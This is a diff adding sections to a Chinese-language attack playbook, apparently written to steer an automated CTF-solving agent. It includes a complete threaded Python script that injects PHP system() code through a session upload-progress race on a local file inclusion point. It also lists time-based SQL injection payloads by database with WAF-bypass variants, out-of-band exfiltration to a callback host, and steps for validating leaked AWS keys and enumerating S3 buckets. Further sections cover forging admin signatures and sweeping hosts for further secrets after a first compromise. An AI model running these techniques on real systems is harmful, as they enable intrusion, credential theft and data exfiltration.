@@ -53,5 +53,36 @@ LFI 有包含点但无文件上传落盘路径时的补链顺序：① `php://fi
 ## 时间盲注方言与自动化骨架（blind sqli time based sleep benchmark pg_sleep binary search）
 延时 oracle 判定：`batch_probe fuzz_payloads` 并发投方言载荷观察耗时聚类——MySQL `SLEEP(5)`/`BENCHMARK(5000000,MD5(1))`、PostgreSQL `pg_sleep(5)`、MSSQL `WAITFOR DELAY '0:0:5'`、Oracle `dbms_pipe.receive_message(('a'),5)`、SQLite `randomblob(200000000)`；WAF 拦关键字用等价写法 `SLEEP(5)/*'/*x*/'*/`、`sleep(5)` 大小写、`sleep\0(5)`。自动化骨架（`python_exec`、`save_name` 复用）：httpx AsyncClient 单会话顺序测（延时函数禁并发，防干扰计时），每字符 ASCII 二分 7 请求，基线耗时先测 3 次取均值，`t>基线+4s` 判真；网络抖动大时改条件布尔盲注（回显差异）优先。无回显无延时的完全盲注走 `callback_listener` DNS/HTTP 外带（Windows `xp_dirtree '\\<回调>\a'`、MySQL `LOAD_FILE(CONCAT('\\\\',(SELECT pwd),'.<回调>\\x'))` 需 SMB，Linux 环境用 `INTO OUTFILE` 写到可 HTTP 读路径）。成功判定：耗时差异稳定可提取数据；3 轮计时无规律排除改布尔。
 
+## LFI session upload_progress 条件竞争标准流程（PHP_SESSION_UPLOAD_PROGRESS race LFI tmp sess）
+前置确认：LFI 包含点 + `session.upload_progress.enabled=On`（`phpinfo` 或默认假设）且能读到 `/tmp/sess_<PHPSESSID>`。**明令禁止仅手工单次 `curl` 试探**——session 文件在请求结束即被清空，单次几乎必败，必须脚本化并发。标准流程：① `python_exec`（`save_name` 复用）起线程 A：`httpx` 循环 POST 目标任意 multipart 端点，表单带 `PHP_SESSION_UPLOAD_PROGRESS=<?php system('cat /flag* /flag 2>/dev/null'); echo 'X_MARKER';?>` 与 `PHP_SESSION_UPLOAD_PROGRESS` 同名表单字段前缀写入（Cookie 带 `PHPSESSID=attacker123`）；② 线程 B：并发 GET LFI 点 `?file=/tmp/sess_attacker123` 循环 ≥200 次读 session 文件；③ 判定信号：任一次响应含 `X_MARKER` 或命令输出即竞态命中，立即记 `fact` 并固化脚本参数再重放收 Flag。会话复用 `http_client` 同名罐 Cookie 或显式 `cookies={"PHPSESSID":"..."}`；单端点无上传点时对任意 POST 接口投递该字段同样写 session。
+
+## LFI 会话竞争最小并发脚本骨架（session upload progress race script skeleton）
+单端点、单会话同步竞争读写，`python_exec` 运行（`save_name` 复用，`timeout` 内收敛，严禁手工单次 curl 瞎试）：
+```python
+import threading, httpx
+BASE="http://TARGET"; SID="tihu123"; hit=threading.Event()
+def writer():
+    while not hit.is_set():
+        httpx.post(BASE+"/", files={"f":("x.txt",b"a")},
+            data={"PHP_SESSION_UPLOAD_PROGRESS":"<?php system('cat /flag* /flag');echo 'X_MARKER';?>"},
+            cookies={"PHPSESSID":SID}, timeout=5)
+def reader():
+    while not hit.is_set():
+        r=httpx.get(f"{BASE}/?page=/tmp/sess_{SID}", cookies={"PHPSESSID":SID}, timeout=5)
+        if "X_MARKER" in r.text: print(r.text); hit.set()
+ts=[threading.Thread(target=writer) for _ in range(4)]+[threading.Thread(target=reader) for _ in range(6)]
+[t.start() for t in ts]; [t.join() for t in ts]
+```
+判定信号：任一响应含 `X_MARKER` 或命令输出（`uid=`/Flag 正文）即命中 → 立即 `hit.set()` 收敛并固化参数重放收 Flag；写线程 4~8 条 + 读线程 4~10 条起步，30s 无果加写线程密度或换 multipart 端点；LFI 点参数名（`page/file/path`）与 session 文件名 `/tmp/sess_<SID>` 先用 `php://filter` 读源码确认。脚本结构：写/读双线程共享 `Event` 停止，读线程命中即全局退出，防挂死。
+
+## S3 对象存储凭据泄露与内部路由串联（S3 aws credentials sts bucket enum internal api）
+排查链：① 拿到疑似凭据（env 泄露 `.env`/`appsettings`/`.aws/credentials`/JS 里的 `AKIA...`）先 `python_exec` 用 `boto3` 验活：`sts.get_caller_identity()` 确认身份ARN；② `s3.list_buckets` 枚举桶 → 逐桶 `list_objects_v2` 找备份/导出/上传目录 → 直接 GET 目标对象读 Flag/配置；③ 无 AWS CLI 时 `python_exec` 用 `SigV4` 手签或 `aws` CLI `--no-verify`；`ssrf` 场景从 `169.254.169.254` IAM 角色接口拿临时凭据后同链打（见 SSRF 节）。④ 串联内部 API：凭据/桶名常是内部服务的配置 — 从泄露的配置文件 `code_inspect search` 提内部域名/端口/路由（`/internal/`、`/api/admin/`），逐条 `http_client` 验证并挂 `target` 节点；桶里拿到的 `.env` 再喂回 ① 形成新凭据链。⑤ 凭据→内网接口→越权重放链（权限联动验证路线）：对每条泄露凭据按序换装三头格式重放内网路由——`Authorization: Bearer <token>`、`X-Api-Key: <key>`、`X-Internal-Auth: <secret>`（先 `batch_probe fuzz_payloads` 对一条探测路由并发试三种头位）；低权会话 + 高权凭据头组合测垂直越权（普通用户 Cookie + admin token 头并投），改 `id/userId/tenant` 参数横向枚举他人对象；桶内 DB dump/JWT_SECRET 直接 `python_exec` 伪造 admin 签名 session 回打 Web 路由。每步实证后才记 `verified`。
+
+## 自定义 Header 签名校验架构级推理（custom header signature hmac reasoning priority）
+**架构级推理优先于暴力枚举：明令禁止无依据暴力枚举数万密钥或 HMAC 候选**。推理优先级清单：① 先扒前端 JS：`curl` 拉全部 JS 后 `code_inspect search` 搜 `signature|sign|hmac|md5|sha256|timestamp|nonce`，定位签名生成函数并 `python_exec` 复现（密钥硬编码、纯时间戳+md5、token+nonce 拼接是三大常态）；② 常见组合按序试：`md5(token+ts)`、`md5(md5(body)+ts)`、`sha256(path+ts+secret)`、`hmac-sha256(key=secret, msg=ts+path)`——用泄露源码或 debug 响应差分反推拼接顺序；③ 查泄露源码/配置（备份文件族、git 泄露、heapdump、env）找 `SECRET`/`SIGN_KEY`；④ 服务端报错差分：故意改时间戳/删字段观察报错文案顺序推断校验项。命中后脚本化生成签名 `save_name` 复用打全部受保护路由。JS 无签名逻辑且无源码时改攻其上游（获取合法 token 的入口）而非爆破。增密线索：JS 混淆时搜 `CryptoJS|jsencrypt|generateSign|axios.interceptors|window.requestSign` 定拦截器；时间窗校验差分——重放 5 分钟前旧签名回「签名过期」即证明 `ts` 参与摘要；sourcemap/webpack chunk 未删时 `code_inspect read_lines` 直接还原生成函数。
+
+## 多 Flag 目标横向收割规范（multi flag lateral harvest checklist）
+拿到首个（或部分）Flag 后立即横向拉网，**严禁停留在同一旧利用点重复提交**——旧利用点已验证成功即整体 `rule_out` 不再重跑。固定横向顺序：① 权限分级接口 → ② 环境变量/邻近服务端口 → ③ 数据库其余库表 → ④ 源码其余控制器路由 → ⑤ 容器内隐藏目录。逐条落地：① 当前会话探测 admin/root 版同路由（`/admin/*`、`role` 参数、管理 API、`X-Role` 头）；② `env` 全读、`ss -tlnp` 看邻近端口，每个新服务/新凭据建新 `TargetNode` 立即打；③ `information_schema.tables` 逐表 dump 头 10 行、`ffuf` 补 `.bak/.sql/.zip` 备份；④ 路由表全列（`/actuator/mappings`、`urlpatterns`、JS 提取）逐个 `untested` 挂账逐个试；⑤ `/opt`、`/root`、`/var/backups`、`/tmp`、docker.sock 挂载与隐藏目录直读。ledger 联动纪律：每收一枚先 `query_ledger(section="flags")` 确认未提交过再 `submit_flag`（防重复提交扣分）；每轮横向动作写黑板 `fact` 保证跨 CHAP 持久；`PARTIAL FLAG ACCEPTED` 回响即强制触发本规范，不逐项执行完不回 Reasoner 报告。
+
 ## XSS Bot 判定信号与场景判别（xss bot detection signals callback echo）
 先判场景再选武器，信号清单：① 题面文字「管理员会查看/review/report 你的提交」→ 外部 Admin Bot 访问你的链接 → `callback_listener start` 收 Cookie，URL 里带 `?q=<payload>`；② 提交后直接回显「过滤提示/报错/Flag」→ 服务端校验 Bot → `batch_probe fuzz_payloads` 并发变体聚类，**不要干等回调**；③ 页面有 meta refresh / 定时 `/api/report` 轮询 → Bot 会自动扫你注入的内容 → 两种打法都通；④ DOM XSS（payload 只在浏览器端进 sink，服务端不处理）→ 必须 `browser_inspect navigate` + `js_expr` 实测渲染。判定信号：`callback_listener poll` 收到带 `d=` Cookie 参数的 GET 即外带成功；Bot 不主动访问时检查 URL 是否需 `URL 编码` 后仍可达、CSP 是否挡了 `img` 外链（改用 `fetch`/`location=`）。Flag 判定：Cookie 里截取、或 Bot 二次访问注入页回显。停损：外部 Bot 场景 3 分钟 poll 无回访 → 换外带协议（img→fetch→location）、换注入位（ref→body→url）；服务端场景连续 2 轮聚类无存活组记 `rule_out`。
